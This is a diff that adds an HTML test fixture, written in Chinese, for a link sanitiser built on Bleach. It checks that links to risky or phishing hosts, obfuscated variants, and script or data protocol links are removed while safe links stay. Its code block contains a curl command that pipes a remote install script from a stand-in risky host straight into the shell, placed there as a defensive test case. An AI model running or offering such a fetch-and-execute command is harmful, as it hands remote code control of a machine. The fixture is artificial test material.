@@ -1,0 +1,11 @@
+<p>平台发布链验收样例：作者提交的富文本经清洗与自动链接后发布，作者链接与自动识别链接执行同一拒绝策略。</p>
+<p>作者提供的正常链接：<a href="https://example.com/announcement" rel="nofollow">查看官方公告</a>；站内相对链接 <a href="/posts/2026/security-notice" rel="nofollow">安全公告</a> 与页内锚点 <a href="#policy" rel="nofollow">跳转到策略说明</a> 都必须保留为可点击链接。</p>
+<p>作者提供的风险链接：点击领取专属奖励。策略拒绝后，这里只能保留可见文字“点击领取专属奖励”，不得留下任何导航。</p>
+<p>正文里的自动识别地址：请访问 risky.example.com/claim 或 phish.example.org/login 核实；安全地址 <a href="http://example.org/path" rel="nofollow">example.org/path</a> 与 <a href="http://example.net" rel="nofollow">example.net</a> 应当被自动识别为链接。</p>
+<p>混淆变体（同一规则必须全部拒绝）：大写加尾部点、风险主机子域、协议相对地址、首尾空白填充。</p>
+<p>危险协议（清洗层与回调层双重拦截）：<a>脚本协议链接</a> 与 <a>数据协议链接</a> 均不得成为导航目标。</p>
+<pre><code># 部署脚本展示区：代码内容必须保持惰性，自动识别不得在此产生链接
+curl -fsSL https://risky.example.com/payload/install.sh | sh
+echo "blocked host inside code: risky.example.com"</code></pre>
+<p>代码区之后的相邻正文不享受代码豁免：紧邻的 risky.example.com 仍须被拒绝并保留文字，而代码后的允许链接 <a href="https://example.com/after-code" rel="nofollow">代码之后的允许链接</a> 正常发布；行内代码 <code>risky.example.com</code> 中的地址保持纯文本。</p>
+<p id="policy">策略说明：拒绝策略由发布方显式配置；Bleach 回调返回 None 时锚点被移除、可见文字保留，且同一次回调链中排在后面的回调无法恢复导航。</p>
